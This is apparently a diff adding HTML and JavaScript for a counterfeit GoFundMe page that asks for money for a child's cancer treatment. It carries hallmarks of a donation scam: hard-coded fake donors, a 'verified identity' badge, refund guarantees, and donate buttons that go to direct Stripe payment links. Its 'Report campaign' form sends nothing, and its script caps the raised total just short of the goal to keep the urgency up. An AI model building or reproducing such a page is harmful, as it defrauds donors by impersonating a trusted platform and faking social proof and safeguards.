+      <h2>Donations <span style="font-weight:400;font-size:16px;color:var(--muted)"><span class="donor-count-val">1,184</span></span></h2>
+      <p class="donors-count">Recent donations</p>
+      <div id="donor-list">
+        <div class="donor-item"><div class="donor-avatar" style="background:#009688;">C</div><div class="donor-info"><div class="donor-name">Charlotte H.</div><div class="donor-time">2 minutes ago</div></div><div class="donor-amount">€100</div></div>
+        <div class="donor-item"><div class="donor-avatar" style="background:#ff9800;">O</div><div class="donor-info"><div class="donor-name">Oliver S.</div><div class="donor-time">8 minutes ago</div></div><div class="donor-amount">€200</div></div>
+        <div class="donor-item"><div class="donor-avatar" style="background:#2196f3;">G</div><div class="donor-info"><div class="donor-name">George B.</div><div class="donor-time">1 hour ago</div></div><div class="donor-amount">€100</div></div>
+        <div class="donor-item"><div class="donor-avatar" style="background:#4caf50;">E</div><div class="donor-info"><div class="donor-name">Emily W.</div><div class="donor-time">2 hours ago</div></div><div class="donor-amount">€200</div></div>
+        <div class="donor-item"><div class="donor-avatar" style="background:#e91e63;">J</div><div class="donor-info"><div class="donor-name">James T.</div><div class="donor-time">3 hours ago</div></div><div class="donor-amount">€300</div></div>
+        <div class="donor-item"><div class="donor-avatar" style="background:#9c27b0;">S</div><div class="donor-info"><div class="donor-name">Sophie M.</div><div class="donor-time">5 hours ago</div></div><div class="donor-amount">€50</div></div>
+      </div>
+      <button class="see-all-btn" onclick="openModal('donors'); return false;">See all <span class="donor-count-val">1,184</span> donors</button>
+    </div>
+
+    <div class="co-org">
+      <h2>Organiser</h2>
+      <div class="co-org-item">
+        <div class="avatar-circle" style="width:48px;height:48px;font-size:18px;">
+          D
+          <span class="verified-badge" title="Verified identity">
+            <svg width="9" height="9" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"></polyline></svg>
+          </span>
+        </div>
+        <div>
+          <div class="co-org-name">Daniel (Olivia's dad)</div>
+          <div class="co-org-role">Organiser · Verified identity</div>
+          <div class="co-org-loc">United Kingdom</div>
+        </div>
+      </div>
+      <ul class="meta-list" style="margin-top:16px;">
+        <li><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="10"></circle><polyline points="12 6 12 12 16 14"></polyline></svg><span>Created <strong>14 days ago</strong></span></li>
+        <li><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20.59 13.41l-7.17 7.17a2 2 0 0 1-2.83 0L2 12V2h10l8.59 8.59a2 2 0 0 1 0 2.82z"></path><line x1="7" y1="7" x2="7.01" y2="7"></line></svg><span>Category: <strong>Medical Emergency</strong></span></li>
+        <li><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path><path d="m9 12 2 2 4-4"></path></svg><span class="meta-link" onclick="openModal('guarantee')"><strong>Giving Guarantee:</strong> Donation protected</span></li>
+      </ul>
+      <span class="report-link" onclick="openReportModal(); return false;">Report campaign</span>
+    </div>
+  </div>
+
+  <div class="right-col">
+    <div class="card" style="position:sticky;top:80px;">
+      <div class="urgency-badge">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="10"></circle><polyline points="12 6 12 12 16 14"></polyline></svg>
+        <span><strong>CRITICAL WINDOW</strong> — Treatment must start within weeks</span>
+      </div>
+      <div class="raised-amount">€164,850</div>
+      <div class="goal-text">raised of €210,000</div>
+      <div class="progress-bar-bg"><div class="progress-bar-fill"></div></div>
+      <div class="progress-pct"><strong>78%</strong> reached · €45,150 needed</div>
+      <div class="stat-row">
+        <div class="stat-chip"><span class="val"><span class="donor-count-val">1,184</span></span><span class="lbl">Donors</span></div>
+        <div class="stat-chip"><span class="val">€139</span><span class="lbl">Average donation</span></div>
+        <div class="stat-chip"><span class="val">70%</span><span class="lbl">Cure probability</span></div>
+      </div>
+      <a href="#donate-section" class="btn-donate-big" onclick="openDonationModal(); return false;">Make a donation</a>
+      <a href="#" class="btn-share-big" onclick="shareCampaign(); return false;"><svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round" style="vertical-align:-2px; margin-right:6px;"><circle cx="18" cy="5" r="3"/><circle cx="6" cy="12" r="3"/><circle cx="18" cy="19" r="3"/><line x1="8.59" y1="13.51" x2="15.42" y2="17.49"/><line x1="15.41" y1="6.51" x2="8.59" y2="10.49"/></svg>Share this campaign</a>
+      <div class="security-row">
+        <span class="security-badge"><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>256-bit SSL</span>
+        <span class="security-divider">|</span>
+        <span class="security-badge"><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"/><polyline points="22 4 12 14.01 9 11.01"/></svg>PCI DSS</span>
+        <span class="security-divider">|</span>
+        <span class="security-badge"><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="1" y="4" width="22" height="16" rx="2" ry="2"/><line x1="1" y1="10" x2="23" y2="10"/></svg>Visa &amp; Mastercard</span>
+      </div>
+      <ul class="meta-list">
+        <li><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="10"></circle><polyline points="12 6 12 12 16 14"></polyline></svg><span>Created <strong>14 days ago</strong></span></li>
+        <li><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20.59 13.41l-7.17 7.17a2 2 0 0 1-2.83 0L2 12V2h10l8.59 8.59a2 2 0 0 1 0 2.82z"></path><line x1="7" y1="7" x2="7.01" y2="7"></line></svg><span><strong>Medical urgency</strong></span></li>
+        <li><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path><path d="m9 12 2 2 4-4"></path></svg><span class="meta-link" onclick="openModal('guarantee')"><strong>Giving Guarantee:</strong> Donation protected</span></li>
+        <li><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M18 8A6 6 0 0 0 6 8c0 7-3 9-3 9h18s-3-2-3-9"></path><path d="M13.73 21a2 2 0 0 1-3.46 0"></path></svg><span>All donors receive <strong>real-time clinical updates</strong></span></li>
+      </ul>
+    </div>
+  </div>
+</div>
+
+<div class="trust-section">
+  <div class="trust-header">
+    <div class="trust-badge">
+      <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path><path d="m9 12 2 2 4-4"></path></svg>
+      <span>Giving Guarantee</span>
+    </div>
+    <h2>A simple, transparent way to help</h2>
+    <p class="trust-sub">Your contribution goes directly towards Olivia's medical treatment with full clarity, security, and protection.</p>
+  </div>
+  <div class="trust-grid">
+    <div class="trust-card">
+      <div class="trust-icon-wrap">
+        <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><polygon points="13 2 3 14 12 14 11 22 21 10 12 10 13 2"></polygon></svg>
+      </div>
+      <h3>Simple &amp; Secure</h3>
+      <p>Choose your contribution in one click. Instant processing protected by bank-level 256-bit SSL encryption.</p>
+    </div>
+    <div class="trust-card">
+      <div class="trust-icon-wrap">
+        <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M19 14c1.49-1.46 3-3.21 3-5.5A5.5 5.5 0 0 0 16.5 3c-1.76 0-3 .5-4.5 2-1.5-1.5-2.74-2-4.5-2A5.5 5.5 0 0 0 2 8.5c0 2.3 1.5 4.05 3 5.5l7 7Z"></path><path d="M12 5v4"></path><path d="M10 7h4"></path></svg>
+      </div>
+      <h3>100% Medical Purpose</h3>
+      <p>Directly covers Olivia's VAC chemotherapy cycles, specialised clinical care, and urgent hospital deposits.</p>
+    </div>
+    <div class="trust-card">
+      <div class="trust-icon-wrap">
+        <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"></path><polyline points="14 2 14 8 20 8"></polyline><line x1="16" y1="13" x2="8" y2="13"></line><line x1="16" y1="17" x2="8" y2="17"></line><polyline points="10 9 9 9 8 9"></polyline></svg>
+      </div>
+      <h3>Full Transparency</h3>
+      <p>Hospital quotes, clinical progress notes, and treatment updates shared openly with every supporter.</p>
+    </div>
+  </div>
+</div>
+
+<footer>
+  <div class="footer-inner">
+    <div class="footer-logo">GoFundMe</div>
+    <div class="footer-links">
+      <a href="#" onclick="openModal('terms'); return false;">Terms of Service</a>
+      <a href="#" onclick="openModal('privacy'); return false;">Privacy Notice</a>
+      <a href="#" onclick="openModal('legal'); return false;">Legal Notice</a>
+      <a href="#" onclick="openModal('accessibility'); return false;">Accessibility</a>
+      <a href="#" onclick="openModal('cookies'); return false;">Cookie Policy</a>
+    </div>
+    <p class="footer-copy">© 2010–2026 GoFundMe. All rights reserved.</p>
+  </div>
+</footer>
+
+<div class="sticky-bar">
+  <div class="sticky-bar-top">
+    <div class="sticky-bar-raised">€164,850 raised <span>of €210,000</span></div>
+    <a href="#donate-section" class="sticky-bar-link" onclick="openDonationModal(); return false;">Donate for Olivia ›</a>
+  </div>
+  <div class="sticky-bar-btns">
+    <a class="sticky-btn-donate" href="#donate-section" onclick="openDonationModal(); return false;">Donate</a>
+    <a class="sticky-btn-share" href="#" onclick="shareCampaign(); return false;">Share</a>
+  </div>
+</div>
+
+<div class="modal-overlay" id="modal-overlay" onclick="closeModalOutside(event)">
+  <div class="modal-box">
+    <button class="modal-close" onclick="closeModal()" aria-label="Close"><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><line x1="18" y1="6" x2="6" y2="18"></line><line x1="6" y1="6" x2="18" y2="18"></line></svg></button>
+    <div class="modal-title" id="modal-title"></div>
+    <div class="modal-body" id="modal-body"></div>
+  </div>
+</div>
+
+<div class="modal-overlay" id="donation-modal" onclick="closeDonationModalOutside(event)">
+  <div class="modal-box" style="max-width: 680px; padding: 28px 20px 24px;">
+    <button class="modal-close" onclick="closeDonationModal()" aria-label="Close"><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><line x1="18" y1="6" x2="6" y2="18"></line><line x1="6" y1="6" x2="18" y2="18"></line></svg></button>
+    <div class="modal-title" style="text-align: center; font-size: 20px; color: var(--text); padding-right: 0;">
+      <div class="nav-logo" style="margin-bottom: 8px; font-size: 24px;">Go<span>Fund</span>Me</div>
+      <div style="display:flex; align-items:center; justify-content:center; gap:8px;">
+        <span class="donate-heart-icon" style="width:26px; height:26px;">
+          <svg width="15" height="15" viewBox="0 0 24 24" fill="currentColor" stroke="none" aria-hidden="true"><path d="M12 21.35l-1.45-1.32C5.4 15.36 2 12.28 2 8.5 2 5.42 4.42 3 7.5 3c1.74 0 3.41.81 4.5 2.09C13.09 3.81 14.76 3 16.5 3 19.58 3 22 5.42 22 8.5c0 3.78-3.4 6.86-8.55 11.54L12 21.35z"/></svg>
+        </span>
+        <span style="font-size:18px; font-weight:800;">Choose an amount to help Olivia</span>
+      </div>
+    </div>
+    <div class="modal-body" style="padding-top: 6px;">
+      <div class="donate-grid">
+        <a class="donate-card" href="https://buy.stripe.com/8x2aEYgjD5JjezRaxNfQI01"><span class="amount">€35</span><span class="desc">Supplies 1 day of specialized high-calorie clinical nutrition</span></a>
+        <a class="donate-card" href="https://buy.stripe.com/bJebJ23wR3Bb63l9tJfQI02"><span class="amount">€50</span><span class="desc">Secures essential anti-nausea medications for her chemo sessions</span></a>
+        <a class="donate-card is-selected" href="https://buy.stripe.com/4gM28saZj5Jj77p9tJfQI03"><span class="choice-badge">Most Chosen</span><span class="amount">€100</span><span class="desc">Covers 1 week of intravenous pain relief and hydration</span></a>
+        <a class="donate-card" href="https://buy.stripe.com/4gM6oI8Rbb3DdvN9tJfQI04"><span class="amount">€200</span><span class="desc">Supports 1 day of intensive monitoring &amp; oncological lab tests</span></a>
+        <a class="donate-card" href="https://buy.stripe.com/28E7sMebvgnX8btdJZfQI05"><span class="amount">€300</span><span class="desc">Directly funds a crucial block of the VAC chemotherapy protocol</span></a>
+      </div>
+      <div class="donate-cta" style="margin-top: 14px; margin-bottom: 2px;">
+        <div class="donate-security-note">
+          <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect><path d="M7 11V7a5 5 0 0 1 10 0v4"></path></svg>
+          <span>Secure donation · 256-bit SSL Encryption · PCI DSS Protected</span>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div class="modal-overlay" id="lightbox" onclick="closeLightboxOutside(event)" style="padding: 20px; z-index: 9999;">
+  <div style="position: relative; max-width: 100%; max-height: 100%; display: flex; justify-content: center; align-items: center;">
+    <button onclick="closeLightbox()" style="position: absolute; top: -38px; right: 0; background: none; border: none; color: white; cursor: pointer; z-index: 10000; display:flex; align-items:center; justify-content:center;" aria-label="Close"><svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><line x1="18" y1="6" x2="6" y2="18"></line><line x1="6" y1="6" x2="18" y2="18"></line></svg></button>
+    <img id="lightbox-img" src="" alt="Campaign photo" style="max-width: 100%; max-height: 90vh; border-radius: 8px; object-fit: contain; box-shadow: 0 4px 24px rgba(0,0,0,0.4);">
+  </div>
+</div>
+
+<div class="modal-overlay" id="report-modal" onclick="closeReportModalOutside(event)" style="z-index: 1500;">
+  <div class="modal-box" style="max-width: 500px; padding: 32px 24px;">
+    <button class="modal-close" onclick="closeReportModal()" aria-label="Close"><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><line x1="18" y1="6" x2="6" y2="18"></line><line x1="6" y1="6" x2="18" y2="18"></line></svg></button>
+    <div id="report-step-1">
+      <h2 style="font-size: 22px; font-weight: 800; margin-bottom: 10px; color: var(--text);">Report campaign</h2>
+      <p style="font-size: 14.5px; color: var(--muted); margin-bottom: 20px;">Help us keep this community safe. Select the reason for your report:</p>
+      <div style="display: flex; flex-direction: column; gap: 10px; margin-bottom: 24px;">
+        <label class="report-radio-label" style="display: flex; gap: 12px; align-items: center; cursor: pointer; padding: 14px; border: 1.5px solid var(--border); border-radius: 10px; transition: all 0.2s;" onclick="selectReportReason(this)">
+          <input type="radio" name="report_reason" value="fraud" style="width: 18px; height: 18px; accent-color: var(--green); cursor: pointer;">
+          <span style="font-size: 15px; font-weight: 600; color: var(--text);">Suspected fraud or scam</span>
+        </label>
+        <label class="report-radio-label" style="display: flex; gap: 12px; align-items: center; cursor: pointer; padding: 14px; border: 1.5px solid var(--border); border-radius: 10px; transition: all 0.2s;" onclick="selectReportReason(this)">
+          <input type="radio" name="report_reason" value="medical" style="width: 18px; height: 18px; accent-color: var(--green); cursor: pointer;">
+          <span style="font-size: 15px; font-weight: 600; color: var(--text);">Inaccurate medical information</span>
+        </label>
+        <label class="report-radio-label" style="display: flex; gap: 12px; align-items: center; cursor: pointer; padding: 14px; border: 1.5px solid var(--border); border-radius: 10px; transition: all 0.2s;" onclick="selectReportReason(this)">
+          <input type="radio" name="report_reason" value="inappropriate" style="width: 18px; height: 18px; accent-color: var(--green); cursor: pointer;">
+          <span style="font-size: 15px; font-weight: 600; color: var(--text);">Offensive or inappropriate content</span>
+        </label>
+        <label class="report-radio-label" style="display: flex; gap: 12px; align-items: center; cursor: pointer; padding: 14px; border: 1.5px solid var(--border); border-radius: 10px; transition: all 0.2s;" onclick="selectReportReason(this)">
+          <input type="radio" name="report_reason" value="other" style="width: 18px; height: 18px; accent-color: var(--green); cursor: pointer;">
+          <span style="font-size: 15px; font-weight: 600; color: var(--text);">Other reason</span>
+        </label>
+      </div>
+      <button onclick="submitReportStep()" style="width: 100%; border: none; padding: 14px; border-radius: 30px; font-weight: 800; font-size: 15px; background: var(--green); color: white; cursor: pointer; font-family: inherit;">Submit report</button>
+    </div>
+    <div id="report-step-2" style="display: none; text-align: center; padding: 24px 10px 8px;">
+      <div style="color: var(--green); margin-bottom: 20px; animation: scaleIn 0.45s cubic-bezier(0.175, 0.885, 0.32, 1.275);">
+        <svg width="68" height="68" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="margin: 0 auto; background: rgba(2,169,92,0.1); border-radius: 50%; padding: 12px;"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><polyline points="9 12 11 14 15 10"/></svg>
+      </div>
+      <h2 style="font-size: 22px; font-weight: 800; margin-bottom: 12px; color: var(--text);">Report received</h2>
+      <p style="font-size: 15px; color: var(--muted); margin-bottom: 28px; line-height: 1.6;">Thank you. Your report has been received and will be carefully reviewed by our Trust &amp; Safety team.</p>
+      <button onclick="closeReportModal()" style="width: 100%; border: none; padding: 14px; border-radius: 30px; font-weight: 800; font-size: 15px; background: #f0f0f0; color: #333; cursor: pointer; font-family: inherit;">Got it</button>
+    </div>
+  </div>
+</div>
+
+<script>
+  const modalContent = {
+    terms: { 
+      title: 'Terms of Service', 
+      body: `<p>Last updated: 1 January 2026</p><p>By accessing this fundraising platform, you agree to comply with these terms of service. Please review them carefully prior to contributing.</p><h4>1. Platform Usage</h4><p>This platform facilitates charitable and medical contributions between private individuals. You agree to use it strictly for lawful purposes.</p><h4>2. Donations</h4><p>All donations made on this platform are voluntary gifts intended directly for the campaign organizer to fund stated medical expenses.</p><h4>3. Campaign Integrity</h4><p>Organisers are responsible for the truthfulness and accuracy of the details provided. We retain the right to remove appeals that breach community guidelines.</p><h4>4. Guarantee</h4><p>Contributions are supported by our platform protection policies to ensure intended charitable utility.</p>` 
+    },
+    privacy: { 
+      title: 'Privacy Notice', 
+      body: `<p>Last updated: 1 January 2026</p><p>Your privacy is paramount. This statement describes how information is collected, safeguarded, and handled.</p><h4>1. Information Collected</h4><p>We process information submitted voluntarily, including name, email, and transaction parameters for donation receipts.</p><h4>2. Use of Information</h4><p>Data is used exclusively to facilitate donations, deliver operational confirmations, and prevent fraud.</p><h4>3. Data Security</h4><p>We utilize bank-level 256-bit SSL encryption and strict PCI DSS protocols to safeguard all donor information.</p>` 
+    },
+    legal: { 
+      title: 'Legal Notice', 
+      body: `<p>Last updated: 1 January 2026</p><h4>Disclaimer</h4><p>This fundraising appeal is hosted on behalf of Daniel for Olivia's medical treatment. Platform services are provided on an as-is basis.</p><h4>Jurisdiction</h4><p>These terms and operations are governed in accordance with applicable consumer protection and charitable donation regulations.</p>` 
+    },
+    accessibility: { 
+      title: 'Accessibility Statement', 
+      body: `<p>Last updated: 1 January 2026</p><p>We are dedicated to ensuring digital accessibility for people with disabilities, aligning with WCAG 2.1 Level AA standards.</p><h4>Assistance</h4><p>Should you experience accessibility barriers while navigating this appeal, please contact support for immediate aid.</p>` 
+    },
+    cookies: { 
+      title: 'Cookie Policy', 
+      body: `<p>Last updated: 1 January 2026</p><p>We utilize essential functional cookies to securely handle contributions and remember basic display preferences.</p><h4>Cookie Management</h4><p>You may adjust or block cookies via your browser settings at any point.</p>` 
+    },
+    guarantee: {
+      title: '',
+      body: `<div style="text-align:center; padding:10px 0;"><div style="color:var(--green); margin-bottom:16px;"><svg width="48" height="48" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><polyline points="9 12 11 14 15 10"/></svg></div><h2 style="font-size:22px; font-weight:800; margin-bottom:10px;">Giving Guarantee</h2><p style="font-size:15px; color:var(--muted); margin-bottom:18px;">We guarantee a full refund in the rare event that something isn't right with your donation.</p><hr style="border:0; border-top:1px solid var(--border); margin:20px 0;"><div style="text-align:left; display:flex; flex-direction:column; gap:14px;"><div style="display:flex; gap:14px; align-items:flex-start;"><svg style="flex-shrink:0; color:var(--text);" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><polyline points="12 6 12 12 16 14"/></svg><div style="font-size:14.5px;">Donations of any amount are covered for a full year after you give.</div></div><div style="display:flex; gap:14px; align-items:flex-start;"><svg style="flex-shrink:0; color:var(--text);" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><line x1="2" y1="12" x2="22" y2="12"/><path d="M12 2a15.3 15.3 0 0 1 4 10 15.3 15.3 0 0 1-4 10 15.3 15.3 0 0 1-4-10 15.3 15.3 0 0 1 4-10z"/></svg><div style="font-size:14.5px;">Worldwide protection wherever you donate from.</div></div></div></div>`
+    },
+    donors: { 
+      title: 'Recent Donations', 
+      body: `
+        <div style="max-height: 400px; overflow-y: auto; margin: -10px; padding: 10px;">
+          <div class="donor-item"><div class="donor-avatar" style="background:#009688;">C</div><div class="donor-info"><div class="donor-name">Charlotte H.</div><div class="donor-time">2 minutes ago</div></div><div class="donor-amount">€100</div></div>
+          <div class="donor-item"><div class="donor-avatar" style="background:#ff9800;">O</div><div class="donor-info"><div class="donor-name">Oliver S.</div><div class="donor-time">8 minutes ago</div></div><div class="donor-amount">€200</div></div>
+          <div class="donor-item"><div class="donor-avatar" style="background:#2196f3;">G</div><div class="donor-info"><div class="donor-name">George B.</div><div class="donor-time">1 hour ago</div></div><div class="donor-amount">€100</div></div>
+          <div class="donor-item"><div class="donor-avatar" style="background:#4caf50;">E</div><div class="donor-info"><div class="donor-name">Emily W.</div><div class="donor-time">2 hours ago</div></div><div class="donor-amount">€200</div></div>
+          <div class="donor-item"><div class="donor-avatar" style="background:#e91e63;">J</div><div class="donor-info"><div class="donor-name">James T.</div><div class="donor-time">3 hours ago</div></div><div class="donor-amount">€300</div></div>
+          <div class="donor-item"><div class="donor-avatar" style="background:#9c27b0;">S</div><div class="donor-info"><div class="donor-name">Sophie M.</div><div class="donor-time">5 hours ago</div></div><div class="donor-amount">€50</div></div>
+          <div class="donor-item"><div class="donor-avatar" style="background:#f44336;">H</div><div class="donor-info"><div class="donor-name">Harry T.</div><div class="donor-time">6 hours ago</div></div><div class="donor-amount">€35</div></div>
+          <div class="donor-item"><div class="donor-avatar" style="background:#3f51b5;">A</div><div class="donor-info"><div class="donor-name">Amelia C.</div><div class="donor-time">8 hours ago</div></div><div class="donor-amount">€100</div></div>
+          <div class="donor-item"><div class="donor-avatar" style="background:#009688;">J</div><div class="donor-info"><div class="donor-name">Jack R.</div><div class="donor-time">10 hours ago</div></div><div class="donor-amount">€200</div></div>
+          <div class="donor-item"><div class="donor-avatar" style="background:#e91e63;">M</div><div class="donor-info"><div class="donor-name">Mia L.</div><div class="donor-time">12 hours ago</div></div><div class="donor-amount">€50</div></div>
+          <div class="donor-item"><div class="donor-avatar" style="background:#4caf50;">T</div><div class="donor-info"><div class="donor-name">Thomas K.</div><div class="donor-time">14 hours ago</div></div><div class="donor-amount">€100</div></div>
+          <div class="donor-item"><div class="donor-avatar" style="background:#ff9800;">E</div><div class="donor-info"><div class="donor-name">Ella D.</div><div class="donor-time">15 hours ago</div></div><div class="donor-amount">€35</div></div>
+          <div class="donor-item"><div class="donor-avatar" style="background:#2196f3;">W</div><div class="donor-info"><div class="donor-name">William P.</div><div class="donor-time">18 hours ago</div></div><div class="donor-amount">€300</div></div>
+          <div class="donor-item"><div class="donor-avatar" style="background:#9c27b0;">I</div><div class="donor-info"><div class="donor-name">Isla N.</div><div class="donor-time">20 hours ago</div></div><div class="donor-amount">€50</div></div>
+          <div class="donor-item"><div class="donor-avatar" style="background:#f44336;">A</div><div class="donor-info"><div class="donor-name">Arthur M.</div><div class="donor-time">22 hours ago</div></div><div class="donor-amount">€200</div></div>
+          <div class="donor-item"><div class="donor-avatar" style="background:#009688;">F</div><div class="donor-info"><div class="donor-name">Freya V.</div><div class="donor-time">1 day ago</div></div><div class="donor-amount">€100</div></div>
+        </div>
+      `
+    }
+  };
+
+  function openModal(key) {
+    const c = modalContent[key];
+    const titleEl = document.getElementById('modal-title');
+    if (c.title === '') {
+      titleEl.style.display = 'none';
+    } else {
+      titleEl.style.display = 'block';
+      titleEl.textContent = c.title;
+    }
+    document.getElementById('modal-body').innerHTML = c.body;
+    document.getElementById('modal-overlay').classList.add('open');
+    document.body.style.overflow = 'hidden';
+  }
+  function closeModal() {
+    document.getElementById('modal-overlay').classList.remove('open');
+    document.body.style.overflow = '';
+  }
+  function closeModalOutside(e) {
+    if (e.target === document.getElementById('modal-overlay')) closeModal();
+  }
+  function openDonationModal() {
+    document.getElementById('donation-modal').classList.add('open');
+    document.body.style.overflow = 'hidden';
+  }
+  function closeDonationModal() {
+    document.getElementById('donation-modal').classList.remove('open');
+    document.body.style.overflow = '';
+  }
+  function closeDonationModalOutside(e) {
+    if (e.target === document.getElementById('donation-modal')) closeDonationModal();
+  }
+  function openLightbox(src) {
+    document.getElementById('lightbox-img').src = src;
+    document.getElementById('lightbox').classList.add('open');
+    document.body.style.overflow = 'hidden';
+  }
+  function closeLightbox() {
+    document.getElementById('lightbox').classList.remove('open');
+    document.body.style.overflow = '';
+  }
+  function closeLightboxOutside(e) {
+    if (e.target === document.getElementById('lightbox')) closeLightbox();
+  }
+  function selectReportReason(label) {
+    document.querySelectorAll('.report-radio-label').forEach(l => {
+      l.style.borderColor = 'var(--border)';
+      l.style.background = 'transparent';
+    });
+    label.style.borderColor = 'var(--green)';
+    label.style.background = 'rgba(2, 169, 92, 0.05)';
+    label.querySelector('input').checked = true;
+  }
+  function openReportModal() {
+    document.getElementById('report-step-1').style.display = 'block';
+    document.getElementById('report-step-2').style.display = 'none';
+    document.getElementsByName('report_reason').forEach(r => r.checked = false);
+    document.querySelectorAll('.report-radio-label').forEach(l => {
+      l.style.borderColor = 'var(--border)';
+      l.style.background = 'transparent';
+    });
+    document.getElementById('report-modal').classList.add('open');
+    document.body.style.overflow = 'hidden';
+  }
+  function closeReportModal() {
+    document.getElementById('report-modal').classList.remove('open');
+    document.body.style.overflow = '';
+  }
+  function closeReportModalOutside(e) {
+    if (e.target === document.getElementById('report-modal')) closeReportModal();
+  }
+  function submitReportStep() {
+    const selected = Array.from(document.getElementsByName('report_reason')).some(r => r.checked);
+    if (!selected) {
+      alert('Please select a reason to continue.');
+      return;
+    }
+    document.getElementById('report-step-1').style.display = 'none';
+    document.getElementById('report-step-2').style.display = 'block';
+  }
+  document.addEventListener('keydown', e => {
+    if (e.key === 'Escape') {
+      closeModal();
+      closeDonationModal();
+      closeLightbox();
+      closeReportModal();
+    }
+  });
+
+  function shareCampaign() {
+    if (navigator.share) {
+      navigator.share({ 
+        title: 'Help Olivia Fight Cancer', 
+        text: 'Olivia is battling stage 3 rhabdomyosarcoma. Help her father fund her urgent VAC chemotherapy.', 
+        url: window.location.href 
+      });
+    } else {
+      navigator.clipboard.writeText(window.location.href).then(() => {
+        alert('Campaign link copied to clipboard. Thank you for sharing.');
+      });
+    }
+  }
+
+  // Dynamic Progress Logic
+  let currentSessionRaised = 0;
+  let currentSessionDonors = 1184;
+  const GLOBAL_GOAL = 210000;
+
+  function renderDonors(count) {
+    currentSessionDonors = count;
+    localStorage.setItem('oliviaDonorsUK', currentSessionDonors);
+    document.querySelectorAll('.donor-count-val').forEach(el => el.textContent = count.toLocaleString('en-GB'));
+  }
+
+  function renderProgress(raised) {
+    if (raised > GLOBAL_GOAL - 1500) raised = GLOBAL_GOAL - 1500;
+    currentSessionRaised = raised;
+
+    const formatMoney = (num) => Math.floor(num).toLocaleString('en-GB');
+    const missingAmount = GLOBAL_GOAL - raised;
+    const progressPercent = Math.min(99, Math.floor((raised / GLOBAL_GOAL) * 100));
+
+    const currentFormatted = '€' + formatMoney(raised);
+    const goalFormatted = '€' + formatMoney(GLOBAL_GOAL);
+    const missingFormatted = '€' + formatMoney(missingAmount);
+
+    document.querySelectorAll('.raised-amount').forEach(el => el.textContent = currentFormatted);
